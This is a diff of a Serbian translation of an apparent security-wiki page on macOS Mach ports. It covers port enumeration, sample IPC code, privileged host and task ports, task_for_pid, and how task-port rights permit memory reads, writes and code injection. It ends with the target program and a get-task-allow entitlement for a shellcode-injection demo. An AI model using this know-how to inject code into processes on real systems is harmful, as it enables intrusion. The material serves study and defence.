+	mach_msg_header_t *msg,
+	mach_msg_option_t option,
+	mach_msg_size_t send_size,
+	mach_msg_size_t rcv_size,
+	mach_port_name_t rcv_name,
+	mach_msg_timeout_t timeout,
+	mach_port_name_t notify);
 ```
-Dohvatite vrednosti iz registara:
+
+Preuzmite vrednosti iz registara:
+
 ```armasm
 reg read $x0 $x1 $x2 $x3 $x4 $x5 $x6
-x0 = 0x0000000124e04ce8 ;mach_msg_header_t (*msg)
-x1 = 0x0000000003114207 ;mach_msg_option_t (option)
-x2 = 0x0000000000000388 ;mach_msg_size_t (send_size)
-x3 = 0x0000000000000388 ;mach_msg_size_t (rcv_size)
-x4 = 0x0000000000001f03 ;mach_port_name_t (rcv_name)
-x5 = 0x0000000000000000 ;mach_msg_timeout_t (timeout)
-x6 = 0x0000000000000000 ;mach_port_name_t (notify)
+      x0 = 0x0000000124e04ce8 ;mach_msg_header_t (*msg)
+      x1 = 0x0000000003114207 ;mach_msg_option_t (option)
+      x2 = 0x0000000000000388 ;mach_msg_size_t (send_size)
+      x3 = 0x0000000000000388 ;mach_msg_size_t (rcv_size)
+      x4 = 0x0000000000001f03 ;mach_port_name_t (rcv_name)
+      x5 = 0x0000000000000000 ;mach_msg_timeout_t (timeout)
+      x6 = 0x0000000000000000 ;mach_port_name_t (notify)
 ```
-Pregledajte zaglavlje poruke proveravajući prvi argument:
+
+Pregledajte zaglavlje poruke i proverite prvi argument:
+
 ```armasm
 (lldb) x/6w $x0
 0x124e04ce8: 0x00131513 0x00000388 0x00000807 0x00001f03
@@ -241,15 +252,17 @@ Pregledajte zaglavlje poruke proveravajući prvi argument:
 ; 0x00000b07 -> mach_port_name_t (msgh_voucher_port)
 ; 0x40000322 -> mach_msg_id_t (msgh_id)
 ```
-Taj tip `mach_msg_bits_t` je veoma čest za omogućavanje odgovora.
 
-### Enumerisanje portova
+Ta vrsta `mach_msg_bits_t` je veoma česta jer omogućava odgovor.
+
+### <span class="translation-source-anchor" id="enumerisanje-portova"></span><span class="translation-source-anchor" id="enumerate-ports"></span>Enumeracija portova
+
 ```bash
 lsmp -p <pid>
 
 sudo lsmp -p 1
 Process (1) : launchd
-name      ipc-object    rights     flags   boost  reqs  recv  send sonce oref  qlimit  msgcount  context            identifier  type
+  name      ipc-object    rights     flags   boost  reqs  recv  send sonce oref  qlimit  msgcount  context            identifier  type
 ---------   ----------  ----------  -------- -----  ---- ----- ----- ----- ----  ------  --------  ------------------ ----------- ------------
 0x00000203  0x181c4e1d  send        --------        ---            2                                                  0x00000000  TASK-CONTROL SELF (1) launchd
 0x00000303  0x183f1f8d  recv        --------     0  ---      1               N        5         0  0x0000000000000000
@@ -263,26 +276,30 @@ name      ipc-object    rights     flags   boost  reqs  recv  send sonce oref  q
 0x00000b03  0x175a5d4d  send        --------        ---            2        ->       16         0  0x0000000000000000 0x00001803  (310) logd
 [...]
 0x000016a7  0x192c743d  recv,send   --TGSI--     0  ---      1     1         Y       16         0  0x0000000000000000
-+     send        --------        ---            1         <-                                       0x00002d03  (81948) seserviced
-+     send        --------        ---            1         <-                                       0x00002603  (74295) passd
-[...]
+                  +     send        --------        ---            1         <-                                       0x00002d03  (81948) seserviced
+                  +     send        --------        ---            1         <-                                       0x00002603  (74295) passd
+                  [...]
 ```
-**name** je podrazumevani naziv dodeljen portu (proverite kako se **povećava** u prva 3 bajta). **`ipc-object`** je **zamaskirani** jedinstveni **identifikator** porta.\
-Takođe obratite pažnju na to kako portovi koji imaju samo pravo **`send`** **identifikuju vlasnika** (naziv porta + pid).\
-Takođe obratite pažnju na upotrebu znaka **`+`**, koji označava **druge taskove povezane na isti port**.
 
-Takođe je moguće koristiti [**procesxp**](https://www.newosxbook.com/tools/procexp.html) da biste videli i **registrovane nazive servisa** (uz onemogućen SIP, zbog potrebe za `com.apple.system-task-port`):
+**Ime** je podrazumevano ime dodeljeno portu (pogledajte kako se **povećava** u prva 3 bajta). **`ipc-object`** je **zamaskirani** jedinstveni **identifikator** porta.\
+Obratite pažnju i na to kako portovi koji imaju samo pravo **`send`** **identifikuju vlasnika** porta (ime porta + pid).\
+Obratite pažnju i na upotrebu **`+`** za označavanje **drugih zadataka povezanih sa istim portom**.
+
+Moguće je koristiti i [**procesxp**](https://www.newosxbook.com/tools/procexp.html) da biste videli **imena registrovanih servisa** (uz isključen SIP zbog potrebe za `com.apple.system-task-port`):
+
 ```
 procesp 1 ports
 ```
+
 Ovaj alat možete instalirati na iOS tako što ćete ga preuzeti sa [http://newosxbook.com/tools/binpack64-256.tar.gz](http://newosxbook.com/tools/binpack64-256.tar.gz)
 
-### Primer koda
+### <span class="translation-source-anchor" id="code-example"></span>Primer koda
 
-Obratite pažnju na to kako **pošiljalac** **alocira** port, kreira **send right** za ime `org.darlinghq.example` i šalje ga **bootstrap serveru**, dok pošiljalac zahteva **send right** za to ime i koristi ga za **slanje poruke**.<sup>[[1]](#references)</sup>
+Obratite pažnju na to kako **pošiljalac** **alocira** port, kreira **pravo na slanje** za ime `org.darlinghq.example` i šalje ga **bootstrap serveru**, dok je pošiljalac zatražio **pravo na slanje** za to ime i iskoristio ga da **pošalje poruku**.<sup>[[1]](#references)</sup>
 
 {{#tabs}}
 {{#tab name="receiver.c"}}
+
 ```c
 // Code from https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html
 // gcc receiver.c -o receiver
@@ -293,64 +310,66 @@ Obratite pažnju na to kako **pošiljalac** **alocira** port, kreira **send righ
 
 int main() {
 
-// Create a new port.
-mach_port_t port;
-kern_return_t kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port);
-if (kr != KERN_SUCCESS) {
-printf("mach_port_allocate() failed with code 0x%x\n", kr);
-return 1;
-}
-printf("mach_port_allocate() created port right name %d\n", port);
+    // Create a new port.
+    mach_port_t port;
+    kern_return_t kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port);
+    if (kr != KERN_SUCCESS) {
+        printf("mach_port_allocate() failed with code 0x%x\n", kr);
+        return 1;
+    }
+    printf("mach_port_allocate() created port right name %d\n", port);
 
 
-// Give us a send right to this port, in addition to the receive right.
-kr = mach_port_insert_right(mach_task_self(), port, port, MACH_MSG_TYPE_MAKE_SEND);
-if (kr != KERN_SUCCESS) {
-printf("mach_port_insert_right() failed with code 0x%x\n", kr);
-return 1;
-}
-printf("mach_port_insert_right() inserted a send right\n");
+    // Give us a send right to this port, in addition to the receive right.
+    kr = mach_port_insert_right(mach_task_self(), port, port, MACH_MSG_TYPE_MAKE_SEND);
+    if (kr != KERN_SUCCESS) {
+        printf("mach_port_insert_right() failed with code 0x%x\n", kr);
+        return 1;
+    }
+    printf("mach_port_insert_right() inserted a send right\n");
 
 
-// Send the send right to the bootstrap server, so that it can be looked up by other processes.
-kr = bootstrap_register(bootstrap_port, "org.darlinghq.example", port);
-if (kr != KERN_SUCCESS) {
-printf("bootstrap_register() failed with code 0x%x\n", kr);
-return 1;
-}
-printf("bootstrap_register()'ed our port\n");
+    // Send the send right to the bootstrap server, so that it can be looked up by other processes.
+    kr = bootstrap_register(bootstrap_port, "org.darlinghq.example", port);
+    if (kr != KERN_SUCCESS) {
+        printf("bootstrap_register() failed with code 0x%x\n", kr);
+        return 1;
+    }
+    printf("bootstrap_register()'ed our port\n");
 
 
-// Wait for a message.
-struct {
-mach_msg_header_t header;
-char some_text[10];
-int some_number;
-mach_msg_trailer_t trailer;
-} message;
+    // Wait for a message.
+    struct {
+        mach_msg_header_t header;
+        char some_text[10];
+        int some_number;
+        mach_msg_trailer_t trailer;
+    } message;
 
-kr = mach_msg(
-&message.header,  // Same as (mach_msg_header_t *) &message.
-MACH_RCV_MSG,     // Options. We're receiving a message.
-0,                // Size of the message being sent, if sending.
-sizeof(message),  // Size of the buffer for receiving.
-port,             // The port to receive a message on.
-MACH_MSG_TIMEOUT_NONE,
-MACH_PORT_NULL    // Port for the kernel to send notifications about this message to.
-);
-if (kr != KERN_SUCCESS) {
-printf("mach_msg() failed with code 0x%x\n", kr);
-return 1;
-}
-printf("Got a message\n");
+    kr = mach_msg(
+        &message.header,  // Same as (mach_msg_header_t *) &message.
+        MACH_RCV_MSG,     // Options. We're receiving a message.
+        0,                // Size of the message being sent, if sending.
+        sizeof(message),  // Size of the buffer for receiving.
+        port,             // The port to receive a message on.
+        MACH_MSG_TIMEOUT_NONE,
+        MACH_PORT_NULL    // Port for the kernel to send notifications about this message to.
+    );
+    if (kr != KERN_SUCCESS) {
+        printf("mach_msg() failed with code 0x%x\n", kr);
+        return 1;
+    }
+    printf("Got a message\n");
 
-message.some_text[9] = 0;
-printf("Text: %s, number: %d\n", message.some_text, message.some_number);
+    message.some_text[9] = 0;
+    printf("Text: %s, number: %d\n", message.some_text, message.some_number);
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="sender.c"}}
+
 ```c
 // Code from https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html
 // gcc sender.c -o sender
@@ -361,141 +380,146 @@ printf("Text: %s, number: %d\n", message.some_text, message.some_number);
 
 int main() {
 
-// Lookup the receiver port using the bootstrap server.
-mach_port_t port;
-kern_return_t kr = bootstrap_look_up(bootstrap_port, "org.darlinghq.example", &port);
-if (kr != KERN_SUCCESS) {
-printf("bootstrap_look_up() failed with code 0x%x\n", kr);
-return 1;
-}
-printf("bootstrap_look_up() returned port right name %d\n", port);
+    // Lookup the receiver port using the bootstrap server.
+    mach_port_t port;
+    kern_return_t kr = bootstrap_look_up(bootstrap_port, "org.darlinghq.example", &port);
+    if (kr != KERN_SUCCESS) {
+        printf("bootstrap_look_up() failed with code 0x%x\n", kr);
+        return 1;
+    }
+    printf("bootstrap_look_up() returned port right name %d\n", port);
 
 
-// Construct our message.
-struct {
-mach_msg_header_t header;
-char some_text[10];
-int some_number;
-} message;
+    // Construct our message.
+    struct {
+        mach_msg_header_t header;
+        char some_text[10];
+        int some_number;
+    } message;
 
-message.header.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
-message.header.msgh_remote_port = port;
-message.header.msgh_local_port = MACH_PORT_NULL;
+    message.header.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+    message.header.msgh_remote_port = port;
+    message.header.msgh_local_port = MACH_PORT_NULL;
 
-strncpy(message.some_text, "Hello", sizeof(message.some_text));
-message.some_number = 35;
+    strncpy(message.some_text, "Hello", sizeof(message.some_text));
+    message.some_number = 35;
 
-// Send the message.
-kr = mach_msg(
-&message.header,  // Same as (mach_msg_header_t *) &message.
-MACH_SEND_MSG,    // Options. We're sending a message.
-sizeof(message),  // Size of the message being sent.
-0,                // Size of the buffer for receiving.
-MACH_PORT_NULL,   // A port to receive a message on, if receiving.
-MACH_MSG_TIMEOUT_NONE,
-MACH_PORT_NULL    // Port for the kernel to send notifications about this message to.
-);
-if (kr != KERN_SUCCESS) {
-printf("mach_msg() failed with code 0x%x\n", kr);
-return 1;
-}
-printf("Sent a message\n");
+    // Send the message.
+    kr = mach_msg(
+        &message.header,  // Same as (mach_msg_header_t *) &message.
+        MACH_SEND_MSG,    // Options. We're sending a message.
+        sizeof(message),  // Size of the message being sent.
+        0,                // Size of the buffer for receiving.
+        MACH_PORT_NULL,   // A port to receive a message on, if receiving.
+        MACH_MSG_TIMEOUT_NONE,
+        MACH_PORT_NULL    // Port for the kernel to send notifications about this message to.
+    );
+    if (kr != KERN_SUCCESS) {
+        printf("mach_msg() failed with code 0x%x\n", kr);
+        return 1;
+    }
+    printf("Sent a message\n");
 }
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-## Privileged Ports
+## <span class="translation-source-anchor" id="privileged-ports"></span>Privilegovani portovi
 
-Neki specijalni portovi omogućavaju zadatku da **izvrši određene osetljive radnje ili pristupi određenim osetljivim podacima** kada nad njima ima prava **SEND**. Ovi portovi su interesantni iz perspektive napadača, kako zbog svojih mogućnosti, tako i zbog mogućnosti **deljenja prava SEND između zadataka**.
+Neki posebni portovi omogućavaju zadatku da **izvrši određene osetljive radnje ili pristupi određenim osetljivim podacima** kada nad njima ima prava **SEND**. Ovi portovi su zanimljivi iz perspektive napadača zbog svojih mogućnosti, ali i zbog mogućnosti da se **prava SEND dele između zadataka**.
 
-### Host Special Ports
+### <span class="translation-source-anchor" id="host-special-ports"></span>Posebni portovi hosta
 
 Ovi portovi su predstavljeni brojem.
 
-Prava **SEND** mogu se dobiti pozivanjem funkcije **`host_get_special_port`**, a prava **RECEIVE** pozivanjem funkcije **`host_set_special_port`**. Međutim, oba poziva zahtevaju port **`host_priv`**, kojem može pristupiti samo root. Štaviše, ranije je root mogao da pozove **`host_set_special_port`** i preotme proizvoljni port, što je, na primer, omogućavalo zaobilaženje code signatures preotimanjem porta `HOST_KEXTD_PORT` (SIP sada to sprečava).
+Prava **SEND** mogu se dobiti pozivanjem **`host_get_special_port`**, a prava **RECEIVE** pozivanjem **`host_set_special_port`**. Međutim, oba poziva zahtevaju port **`host_priv`**, kojem može da pristupi samo root. Pored toga, ranije je root mogao da pozove **`host_set_special_port`** i preuzme kontrolu nad proizvoljnim portom, što je, na primer, omogućavalo zaobilaženje potpisa koda preuzimanjem kontrole nad `HOST_KEXTD_PORT` (SIP to sada sprečava).
 
-Oni su podeljeni u 2 grupe: **prvih 7 portova je u vlasništvu kernela** — 1 je `HOST_PORT`, 2 je `HOST_PRIV_PORT`, 3 je `HOST_IO_MASTER_PORT`, a 7 je `HOST_MAX_SPECIAL_KERNEL_PORT`.\
-Portovi počev od broja **8** su **u vlasništvu system daemons** i mogu se pronaći deklarisani u [**`host_special_ports.h`**](https://opensource.apple.com/source/xnu/xnu-4570.1.46/osfmk/mach/host_special_ports.h.auto.html).
+Podeljeni su u 2 grupe: **prvih 7 portova pripada kernelu**; port 1 je `HOST_PORT`, port 2 je `HOST_PRIV_PORT` , port 3 je `HOST_IO_MASTER_PORT`, a port 7 je `HOST_MAX_SPECIAL_KERNEL_PORT`.\
+Portovi **od** broja **8** nadalje **pripadaju sistemskim demonima**, a njihove deklaracije mogu se naći u [**`host_special_ports.h`**](https://opensource.apple.com/source/xnu/xnu-4570.1.46/osfmk/mach/host_special_ports.h.auto.html).
 
-- **Host port**: Ako proces ima privilegiju **SEND** nad ovim portom, može dobiti **informacije** o **sistemu** pozivanjem njegovih rutina, kao što su:
-- `host_processor_info`: Dobijanje informacija o procesoru
-- `host_info`: Dobijanje informacija o hostu
-- `host_virtual_physical_table_info`: Tabela virtuelnih/fizičkih stranica (zahteva MACH_VMDEBUG)
-- `host_statistics`: Dobijanje statistike hosta
-- `mach_memory_info`: Dobijanje rasporeda kernel memorije
-- **Host Priv port**: Proces sa pravom **SEND** nad ovim portom može izvršavati **privilegovane radnje**, kao što su prikazivanje podataka o pokretanju sistema ili pokušaj učitavanja kernel ekstenzije. **Proces mora biti root** da bi dobio ovu dozvolu.
-- Pored toga, za pozivanje API-ja **`kext_request`** potrebni su i drugi entitlements **`com.apple.private.kext*`**, koji se dodeljuju samo Apple binarnim datotekama.
-- Ostale rutine koje mogu biti pozvane su:
-- `host_get_boot_info`: Dobijanje `machine_boot_info()`
-- `host_priv_statistics`: Dobijanje privilegovane statistike
-- `vm_allocate_cpm`: Alociranje kontinualne fizičke memorije
-- `host_processors`: Slanje prava SEND procesorima hosta
-- `mach_vm_wire`: Učiniti memoriju rezidentnom
-- Pošto **root** može pristupiti ovoj dozvoli, može pozvati `host_set_[special/exception]_port[s]` kako bi **preoteo host special ili exception portove**.
+- **Port hosta**: Ako proces ima pravo **SEND** nad ovim portom, može da dobije **informacije** o **sistemu** pozivanjem njegovih rutina, kao što su:
+  - `host_processor_info`: Dobijanje informacija o procesoru
+  - `host_info`: Dobijanje informacija o hostu
+  - `host_virtual_physical_table_info`: Tabela virtuelnih/fizičkih stranica (zahteva MACH_VMDEBUG)
+  - `host_statistics`: Dobijanje statistike hosta
+  - `mach_memory_info`: Dobijanje rasporeda memorije kernela
+- **Privilegovani port hosta**: Proces sa pravom **SEND** nad ovim portom može da izvršava **privilegovane radnje**, kao što su prikazivanje podataka o pokretanju sistema ili pokušaj učitavanja ekstenzije kernela. **Proces mora da bude root** da bi dobio ovu dozvolu.
+  - Pored toga, za pozivanje API-ja **`kext_request`** potrebni su dodatni entitlements **`com.apple.private.kext*`**, koji se dodeljuju samo Apple binarnim datotekama.
+  - Ostale rutine koje se mogu pozvati su:
+    - `host_get_boot_info`: Dobijanje `machine_boot_info()`
+    - `host_priv_statistics`: Dobijanje privilegovane statistike
+    - `vm_allocate_cpm`: Dodeljivanje neprekidnog bloka fizičke memorije
+    - `host_processors`: Slanje prava procesorima hosta
+    - `mach_vm_wire`: Obezbeđivanje stalne prisutnosti memorije
+  - Pošto **root** može da dobije ovu dozvolu, mogao bi da pozove `host_set_[special/exception]_port[s]` da **preuzme kontrolu nad posebnim portovima hosta ili portovima za izuzetke**.
 
-Moguće je **prikazati sve host special portove** pokretanjem:
+Moguće je **videti sve posebne portove hosta** pokretanjem:
+
 ```bash
 procexp all ports | grep "HSP"
 ```
-### Posebni portovi task-a
 
-Ovo su portovi rezervisani za dobro poznate servise. Moguće ih je čitati/podešavati pozivanjem `task_[get/set]_special_port`. Mogu se pronaći u datoteci `task_special_ports.h`:
+### <span class="translation-source-anchor" id="posebni-portovi-task-a"></span><span class="translation-source-anchor" id="task-special-ports"></span>Specijalni portovi zadatka
+
+Ovo su portovi rezervisani za dobro poznate servise. Moguće ih je dobiti ili postaviti pozivanjem `task_[get/set]_special_port`. Mogu se pronaći u `task_special_ports.h`:
+
 ```c
 typedef	int	task_special_port_t;
 
 #define TASK_KERNEL_PORT	1	/* Represents task to the outside
-world.*/
+					   world.*/
 #define TASK_HOST_PORT		2	/* The host (priv) port for task.  */
 #define TASK_BOOTSTRAP_PORT	4	/* Bootstrap environment for task. */
 #define TASK_WIRED_LEDGER_PORT	5	/* Wired resource ledger for task. */
 #define TASK_PAGED_LEDGER_PORT	6	/* Paged resource ledger for task. */
 ```
-From [here](https://web.mit.edu/darwin/src/modules/xnu/osfmk/man/task_get_special_port.html):<sup>[[8]](#references)</sup>
 
-- **TASK_KERNEL_PORT**\[task-self send right]: Port koji se koristi za kontrolu ovog task-a. Koristi se za slanje poruka koje utiču na task. Ovo je port koji vraća **mach_task_self (see Task Ports below)**.
-- **TASK_BOOTSTRAP_PORT**\[bootstrap send right]: Bootstrap port task-a. Koristi se za slanje poruka kojima se zahteva vraćanje portova drugih sistemskih servisa.
-- **TASK_HOST_NAME_PORT**\[host-self send right]: Port koji se koristi za zahtevanje informacija o host-u koji sadrži task. Ovo je port koji vraća **mach_host_self**.
-- **TASK_WIRED_LEDGER_PORT**\[ledger send right]: Port koji imenuje izvor iz kojeg ovaj task dobija svoju wired kernel memoriju.
-- **TASK_PAGED_LEDGER_PORT**\[ledger send right]: Port koji imenuje izvor iz kojeg ovaj task dobija svoju podrazumevanu memoriju kojom se upravlja.
+Od [ovde](https://web.mit.edu/darwin/src/modules/xnu/osfmk/man/task_get_special_port.html):<sup>[[8]](#references)</sup>
 
-### Task Ports
+- **TASK_KERNEL_PORT**\[pravo slanja za sopstveni zadatak]: Port koji se koristi za upravljanje ovim zadatkom. Koristi se za slanje poruka koje utiču na zadatak. To je port koji vraća **mach_task_self (pogledajte Portovi zadataka u nastavku)**.
+- **TASK_BOOTSTRAP_PORT**\[bootstrap pravo slanja]: Bootstrap port zadatka. Koristi se za slanje poruka kojima se zahteva vraćanje portova drugih sistemskih servisa.
+- **TASK_HOST_NAME_PORT**\[pravo slanja za sopstveni host]: Port koji se koristi za traženje informacija o hostu na kojem se zadatak nalazi. To je port koji vraća **mach_host_self**.
+- **TASK_WIRED_LEDGER_PORT**\[pravo slanja za ledger]: Port koji označava izvor iz kojeg ovaj zadatak dobija svoju ožičenu memoriju kernela.
+- **TASK_PAGED_LEDGER_PORT**\[pravo slanja za ledger]: Port koji označava izvor iz kojeg ovaj zadatak dobija svoju podrazumevanu upravljanu memoriju.
 
-Mach prvobitno nije imao „procese“, već „task-ove“, koji su se smatrali više kontejnerima thread-ova. Kada je Mach spojen sa BSD-om, **svaki task je povezan sa jednim BSD procesom**. Zbog toga svaki BSD proces ima detalje potrebne da bude proces, a svaki Mach task takođe ima svoje unutrašnje funkcionisanje (osim nepostojećeg pid 0, koji predstavlja `kernel_task`).
+### <span class="translation-source-anchor" id="task-ports"></span>Portovi zadataka
 
-Postoje dve veoma zanimljive funkcije povezane sa ovim:<sup>[[7]](#references)</sup>
+Mach prvobitno nije imao „procese”, već „zadatke”, koji su se smatrali nečim nalik kontejnerima za niti. Kada je Mach spojen sa BSD-om, **svaki zadatak je povezan sa BSD procesom**. Zato svaki BSD proces ima podatke koji su mu potrebni da bude proces, a svaki Mach zadatak ima i svoje unutrašnje mehanizme (osim nepostojećeg procesa sa PID-om 0, koji je `kernel_task`).
 
-- `task_for_pid(target_task_port, pid, &task_port_of_pid)`: Dobija SEND right za task port task-a povezanog sa procesom određenim argumentom `pid` i prosleđuje ga naznačenom `target_task_port`-u (što je obično task pozivaoca koji je koristio `mach_task_self()`, ali može biti SEND port preko drugog task-a).
-- `pid_for_task(task, &pid)`: Na osnovu SEND right-a ka task-u pronalazi sa kojim PID-om je taj task povezan.
+Postoje dve veoma zanimljive funkcije povezane s tim:<sup>[[7]](#references)</sup>
 
-Da bi izvršavao akcije unutar task-a, task-u je bio potreban `SEND` right ka samom sebi, dobijen pozivanjem `mach_task_self()` (koji koristi `task_self_trap` (28)). Sa ovom dozvolom task može da izvršava nekoliko akcija, kao što su:
+- `task_for_pid(target_task_port, pid, &task_port_of_pid)`: Pribavlja pravo SEND za port zadatka povezanog sa procesom navedenim pomoću `pid` i daje ga naznačenom `target_task_port` (što je obično zadatak pozivaoca koji je koristio `mach_task_self()`, ali može biti i SEND port za drugi zadatak).
+- `pid_for_task(task, &pid)`: Na osnovu prava SEND za zadatak, pronalazi PID sa kojim je taj zadatak povezan.
 
-- `task_threads`: Dobija SEND right nad svim task portovima thread-ova tog task-a
-- `task_info`: Dobija informacije o task-u
-- `task_suspend/resume`: Suspenduje ili nastavlja task
+Da bi obavljao radnje unutar sebe, zadatku je bilo potrebno pravo `SEND` nad samim sobom, koje dobija pozivanjem `mach_task_self()` (koji koristi `task_self_trap` (28)). Sa tom dozvolom zadatak može da obavlja više radnji, kao što su:
+
+- `task_threads`: Pribavljanje prava SEND za sve portove niti zadatka
+- `task_info`: Pribavljanje informacija o zadatku
+- `task_suspend/resume`: Suspendovanje ili nastavljanje zadatka
 - `task_[get/set]_special_port`
-- `thread_create`: Kreira thread
-- `task_[get/set]_state`: Kontroliše stanje task-a
-- i još mnogo toga može se pronaći u [**mach/task.h**](https://github.com/phracker/MacOSX-SDKs/blob/master/MacOSX11.3.sdk/System/Library/Frameworks/Kernel.framework/Versions/A/Headers/mach/task.h)
+- `thread_create`: Kreiranje niti
+- `task_[get/set]_state`: Upravljanje stanjem zadatka
+- i još toga što se može naći u [**mach/task.h**](https://github.com/phracker/MacOSX-SDKs/blob/master/MacOSX11.3.sdk/System/Library/Frameworks/Kernel.framework/Versions/A/Headers/mach/task.h)
 
 > [!CAUTION]
-> Imajte na umu da je sa SEND right-om nad task port-om **drugog task-a** moguće izvršavati ovakve akcije nad drugim task-om.
+> Imajte na umu da je, uz pravo SEND nad portom **drugog zadatka**, moguće obavljati takve radnje nad tim drugim zadatkom.
 
-Pored toga, task port je takođe **`vm_map`** port, koji pozivaocu omogućava da **čita i menja memoriju** unutar task-a pomoću funkcija kao što su `vm_read()` i `vm_write()`. To znači da task sa SEND rights nad task port-om drugog task-a može da **ubaci kod u taj task**.
+Pored toga, port zadatka je ujedno i port **`vm_map`**, koji pozivaocu omogućava da **čita memoriju unutar zadatka i manipuliše njome** pomoću funkcija kao što su `vm_read()` i `vm_write()`. To znači da zadatak koji ima prava SEND nad portom drugog zadatka može da **ubaci kod u taj zadatak**.
 
-Ne zaboravite da je **kernel takođe task**. Ako neko uspe da dobije **SEND permissions** nad **`kernel_task`**-om, moći će da natera kernel da izvršava bilo šta (jailbreak-ovi).
+Imajte na umu da je i **kernel zadatak**, pa ako neko uspe da dobije **SEND dozvole** nad **`kernel_task`**, moći će da natera kernel da izvrši bilo šta (jailbreak).
 
-- Pozovite `mach_task_self()` da biste **dobili ime** ovog porta za task pozivaoca. Ovaj port se samo **nasleđuje** kroz **`exec()`**; novi task kreiran pomoću `fork()` dobija novi task port (kao poseban slučaj, task takođe dobija novi task port nakon `exec()`-a u suid binary-ju). Jedini način da se pokrene task i dobije njegov port jeste izvođenje ["port swap dance"](https://robert.sesek.com/2014/1/changes_to_xnu_mach_ipc.html) tokom poziva `fork()`.
-- Ovo su ograničenja za pristup portu (iz `macos_task_policy` u binary-ju `AppleMobileFileIntegrity`):
-- Ako aplikacija ima **`com.apple.security.get-task-allow` entitlement**, procesi **istog user-a** mogu da pristupe task port-u (Xcode ga obično dodaje za debugging). Proces **notarization**-a to neće dozvoliti u production izdanjima.
-- Aplikacije sa **`com.apple.system-task-ports`** entitlement-om mogu da dobiju **task port za bilo koji** proces, osim kernela. U starijim verzijama zvao se **`task_for_pid-allow`**. Ovo se dodeljuje samo Apple aplikacijama.
-- **Root može da pristupi task portovima** aplikacija koje nisu kompajlirane sa **hardened** runtime-om (i koje nisu od Apple-a).
+- Pozovite `mach_task_self()` da biste **dobili ime** ovog porta za zadatak pozivaoca. Ovaj port se **nasleđuje** samo pri **`exec()`**; novi zadatak kreiran pomoću `fork()` dobija novi port zadatka (kao poseban slučaj, zadatak takođe dobija novi port zadatka posle `exec()`u suid binarnoj datoteci). Jedini način da se pokrene zadatak i dobije njegov port jeste da se izvede ["ples zamene portova"](https://robert.sesek.com/2014/1/changes_to_xnu_mach_ipc.html) tokom izvršavanja `fork()`.
+- Ovo su ograničenja za pristup portu (iz `macos_task_policy` iz binarne datoteke `AppleMobileFileIntegrity`):
+  - Ako aplikacija ima **`com.apple.security.get-task-allow` entitlement**, procesi **istog korisnika mogu da pristupe portu zadatka** (Xcode ga obično dodaje radi otklanjanja grešaka). Proces **notarizacije** neće dozvoliti taj entitlement u produkcionim izdanjima.
+  - Aplikacije sa entitlementom **`com.apple.system-task-ports`** mogu da dobiju **port zadatka za bilo koji** proces, osim kernela. U starijim verzijama zvao se **`task_for_pid-allow`**. Dodeljuje se samo Apple aplikacijama.
+  - **Root može da pristupi portovima zadataka** aplikacija koje **nisu** kompajlirane sa **hardened** runtime okruženjem (i koje nisu Apple aplikacije).
 
-**Task name port:** Neprivilegovana verzija _task port_-a. Referencira task, ali ne omogućava njegovu kontrolu. Jedina funkcija koja je, po svemu sudeći, dostupna preko njega jeste `task_info()`.
+**Port imena zadatka:** Neprivilegovana verzija _porta zadatka_. Upućuje na zadatak, ali ne omogućava upravljanje njime. Izgleda da je jedino što je preko njega dostupno `task_info()`.
 
-### Thread Ports
+### <span class="translation-source-anchor" id="thread-ports"></span>Portovi niti
 
-Thread-ovi takođe imaju povezane portove, koji su vidljivi iz task-a koji poziva **`task_threads`**, kao i iz procesora pomoću `processor_set_threads`. SEND right ka thread port-u omogućava korišćenje funkcija iz `thread_act` podsistema, kao što su:
+Niti takođe imaju pridružene portove, koji su vidljivi zadatku koji pozove **`task_threads`** i procesoru preko `processor_set_threads`. Pravo SEND nad portom niti omogućava korišćenje funkcija iz podsistema `thread_act`, kao što su:
 
 - `thread_terminate`
 - `thread_[get/set]_state`
@@ -504,11 +528,11 @@ Thread-ovi takođe imaju povezane portove, koji su vidljivi iz task-a koji poziv
 - `thread_info`
 - ...
 
-Bilo koji thread može da dobije ovaj port pozivanjem **`mach_thread_sef`**.
+Svaka nit može da dobije ovaj port pozivanjem **`mach_thread_sef`**.
 
-### Shellcode Injection in thread via Task port
+### <span class="translation-source-anchor" id="shellcode-injection-in-thread-via-task-port"></span>Ubrizgavanje shellcode-a u nit preko porta zadatka
 
-Shellcode možete preuzeti sa:
+Shellcode možete preuzeti odavde:
 
 
 {{#ref}}
@@ -517,6 +541,7 @@ Shellcode možete preuzeti sa:
 
 {{#tabs}}
 {{#tab name="mysleep.m"}}
+
 ```objectivec
 // clang -framework Foundation mysleep.m -o mysleep
 // codesign --entitlements entitlements.plist -s - mysleep
@@ -524,48 +549,52 @@ Shellcode možete preuzeti sa:
 #import <Foundation/Foundation.h>
 
 double performMathOperations() {
-double result = 0;
-for (int i = 0; i < 10000; i++) {
-result += sqrt(i) * tan(i) - cos(i);
-}
-return result;
+    double result = 0;
+    for (int i = 0; i < 10000; i++) {
+        result += sqrt(i) * tan(i) - cos(i);
+    }
+    return result;
 }
 
 int main(int argc, const char * argv[]) {
-@autoreleasepool {
-NSLog(@"Process ID: %d", [[NSProcessInfo processInfo]
+    @autoreleasepool {
+        NSLog(@"Process ID: %d", [[NSProcessInfo processInfo]
 processIdentifier]);
-while (true) {
-[NSThread sleepForTimeInterval:5];
+        while (true) {
+            [NSThread sleepForTimeInterval:5];
 
-performMathOperations();  // Silent action
+            performMathOperations();  // Silent action
 
-[NSThread sleepForTimeInterval:5];
-}
-}
-return 0;
+            [NSThread sleepForTimeInterval:5];
+        }
+    }
+    return 0;
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="entitlements.plist"}}
+
 ```xml
 <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
 <plist version="1.0">
 <dict>
-<key>com.apple.security.get-task-allow</key>
-<true/>
+    <key>com.apple.security.get-task-allow</key>
+    <true/>
 </dict>
 </plist>
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
